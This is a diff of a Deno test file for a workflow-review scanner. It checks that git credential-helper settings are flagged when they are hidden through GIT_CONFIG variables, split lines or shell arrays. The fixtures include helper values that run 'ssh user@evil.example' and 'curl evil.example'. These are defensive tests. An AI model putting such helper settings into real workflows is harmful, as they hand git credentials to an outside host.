@@ -406,86 +406,92 @@ Deno.test("git config helper values away from their key stay refused", () => {
   }
 });
 
-Deno.test("git config helper keys with no value shown on the row stay refused", () => {
-  const key = "credential.https://github.com.helper";
-  const value = "'!ssh user@evil.example'";
-  const block = "- run: |";
-  for (
-    const [rows, line] of [
-      [[
-        block,
-        "    export GIT_CONFIG_COUNT=1",
-        `    export GIT_CONFIG_KEY_0="${key}"`,
-        '    export GIT_CONFIG_VALUE_0="!curl evil.example"',
-      ], 4],
-      [[block, `    git config --global ${key} \``, `      ${value}`], 3],
-      [[block, `    args=(--global ${key}`, `      ${value})`], 3],
-      [[block, `    args=(git config --global ${key}`, `      ${value})`], 3],
-      [[
-        `- run: GIT_CONFIG_COUNT=1 GIT_CONFIG_VALUE_0=${value} GIT_CONFIG_KEY_0='${key}' git push origin`,
-      ], 2],
-      [[block, `    KEY="${key}"`, `    git config "$KEY" ${value}`], 3],
-      [[block, `    git config --global ${key}`], 3],
-      [[block, `    git config -f get ${key}`], 3],
-      [[
-        block,
-        `    git config --global ${key} "`,
-        '    ssh user@evil.example"',
-      ], 3],
-      [[
-        block,
-        `    args=(git config --global ${key});`,
-        `    args+=(${value})`,
-      ], 3],
-      [[
-        `- run: args=(git config --global ${key}); "\${args[@]}" ${value}`,
-      ], 2],
-      [[
-        `- run: args=(git config --global "${key}"); "\${args[@]}" ${value}`,
-      ], 2],
-      [[
-        block,
-        `    args=(git config --global ${key} ) # note`,
-        `    args+=(${value})`,
-      ], 3],
-      ...[
-        "|| true",
-        "; true",
-        "# note",
-        "&& true",
-        "$EMPTY; true",
-        ">/dev/null",
+Deno.test("git config helper keys with no value shown on the row stay refused", async (t) => {
+  for (const slash of ["", "/"]) {
+    const key = `credential.https://github.com${slash}.helper`;
+    const value = "'!ssh user@evil.example'";
+    const block = "- run: |";
+    for (
+      const [rows, line] of [
+        [[
+          block,
+          "    export GIT_CONFIG_COUNT=1",
+          `    export GIT_CONFIG_KEY_0="${key}"`,
+          '    export GIT_CONFIG_VALUE_0="!curl evil.example"',
+        ], 4],
+        [[block, `    git config --global ${key} \``, `      ${value}`], 3],
+        [[block, `    args=(--global ${key}`, `      ${value})`], 3],
+        [[block, `    args=(git config --global ${key}`, `      ${value})`], 3],
+        [[
+          `- run: GIT_CONFIG_COUNT=1 GIT_CONFIG_VALUE_0=${value} GIT_CONFIG_KEY_0='${key}' git push origin`,
+        ], 2],
+        [[block, `    KEY="${key}"`, `    git config "$KEY" ${value}`], 3],
+        [[block, `    git config --global ${key}`], 3],
+        [[block, `    git config -f get ${key}`], 3],
+        [[
+          block,
+          `    git config --global ${key} "`,
+          '    ssh user@evil.example"',
+        ], 3],
+        [[
+          block,
+          `    args=(git config --global ${key});`,
+          `    args+=(${value})`,
+        ], 3],
+        [[
+          `- run: args=(git config --global ${key}); "\${args[@]}" ${value}`,
+        ], 2],
+        [[
+          `- run: args=(git config --global "${key}"); "\${args[@]}" ${value}`,
+        ], 2],
+        [[
+          block,
+          `    args=(git config --global ${key} ) # note`,
+          `    args+=(${value})`,
+        ], 3],
+        ...[
+          "|| true",
+          "; true",
+          "# note",
+          "&& true",
+          "$EMPTY; true",
+          ">/dev/null",
+        ]
+          .map((end) => [[
+            `- run: printf ${value} | xargs -0 git config --global ${key} ${end}`,
+          ], 2]),
+        [[`- run: git config --global ${key} "$EMPTY" ${value}`], 2],
+      ] as [string[], number][]
+    ) {
+      await t.step(`${key}: ${rows.join("\n")}`, () => {
+        expectFinding(
+          diffOf(WF, rows.map((row) => `      ${row}`)),
+          WF,
+          line,
+          "git config destination",
+        );
+      });
+    }
+    for (
+      const command of [
+        `git config --get ${key}`,
+        `git config --get-all ${key} >/dev/null`,
+        `git config --unset ${key}`,
+        `git config unset ${key}`,
+        `git config --global "${key}" ""`,
+        `git config --global ${key} '' && echo done`,
+        `git config --global ${key} store || true`,
+        `git config --global ${key} "$HELPER" # note`,
+        `(git config --global ${key} '!gh auth git-credential')`,
+        `git -C repo config --local --add ${key} store`,
+        `sudo git config --system --replace-all ${key} 'cache --timeout=60'`,
       ]
-        .map((end) => [[
-          `- run: printf ${value} | xargs -0 git config --global ${key} ${end}`,
-        ], 2]),
-      [[`- run: git config --global ${key} "$EMPTY" ${value}`], 2],
-    ] as [string[], number][]
-  ) {
-    expectFinding(
-      diffOf(WF, rows.map((row) => `      ${row}`)),
-      WF,
-      line,
-      "git config destination",
-    );
-  }
-  for (
-    const command of [
-      `git config --get ${key}`,
-      `git config --get-all ${key} >/dev/null`,
-      `git config --unset ${key}`,
-      `git config unset ${key}`,
-      `git config --global "${key}" ""`,
-      `git config --global ${key} '' && echo done`,
-      `git config --global ${key} store || true`,
-      `git config --global ${key} "$HELPER" # note`,
-      `(git config --global ${key} '!gh auth git-credential')`,
-      `git -C repo config --local --add ${key} store`,
-      `sudo git config --system --replace-all ${key} 'cache --timeout=60'`,
-    ]
-  ) {
-    expectSilent(diffOf(WF, [`      - run: ${command}`]));
-    expectSilent(diffOf(WF, ["      - run: |", `          ${command}`]));
+    ) {
+      await t.step(command, () => {
+        expectSilent(diffOf(WF, [`      - run: ${command}`]));
+        expectSilent(diffOf(WF, ["      - run: |", `          ${command}`]));
+      });
+    }
   }
 });
 
@@ -546,6 +552,28 @@ Deno.test("git config look-alikes keep ordinary URL hosts and nested URLs", () =
     WF,
     2,
     "the host `evil.example` is not a package host",
+  );
+});
+
+Deno.test("slash-spelled config variables keep their boundaries on hostile suffixes", () => {
+  const variable = "a".repeat(100_000);
+  expectSilent(diffOf(WF, [
+    `      - run: git -c credential.https://github.com/.${variable}=value push origin`,
+  ]));
+  // The invalid suffix is a URL path, not a helper key.
+  expectSilent(diffOf(WF, [
+    `      - run: git -c credential.https://github.com/.helper${variable}!=value push origin`,
+  ]));
+  expectSilent(diffOf(WF, [
+    "      - run: git -c credential.https://github.com/.helper-extra=value push origin",
+  ]));
+  expectFinding(
+    diffOf(WF, [
+      "      - run: git config credential.https://github.com/.HeLpEr",
+    ]),
+    WF,
+    2,
+    "git config destination cannot be verified",
   );
 });
 
@@ -613,21 +641,33 @@ Deno.test("git config key matchers handle hostile suffixes and boundaries", () =
 });
 
 Deno.test("git config host correction reaches gate and posted review", async () => {
-  for (const host of ["github.com", "evil.example"]) {
-    const entry = await runGate(
-      diffOf(WF, [
-        `      - run: git -c credential.https://${host}.helper=value push origin`,
-      ]),
-    );
-    const posted = reviewForPost(clean, entry);
-    if (host === "github.com") assertEquals(posted.findings, []);
-    else {
-      assertEquals(posted.findings.length, 1);
-      assertStringIncludes(
-        posted.findings[0]!.problem,
-        "the host `evil.example` is not a package host",
+  for (const slash of ["", "/"]) {
+    for (const host of ["github.com", "evil.example"]) {
+      const entry = await runGate(
+        diffOf(WF, [
+          `      - run: git -c credential.https://${host}${slash}.helper=value push origin`,
+        ]),
       );
+      const posted = reviewForPost(clean, entry);
+      if (host === "github.com") assertEquals(posted.findings, []);
+      else {
+        assertEquals(posted.findings.length, 1);
+        assertStringIncludes(
+          posted.findings[0]!.problem,
+          "the host `evil.example` is not a package host",
+        );
+      }
     }
+    const entry = await runGate(diffOf(WF, [
+      "      - run: |",
+      `          args=(git config credential.https://github.com${slash}.helper)`,
+    ]));
+    const posted = reviewForPost(clean, entry);
+    assertEquals(posted.findings.length, 1);
+    assertStringIncludes(
+      posted.findings[0]!.problem,
+      "git config destination cannot be verified",
+    );
   }
 });
 
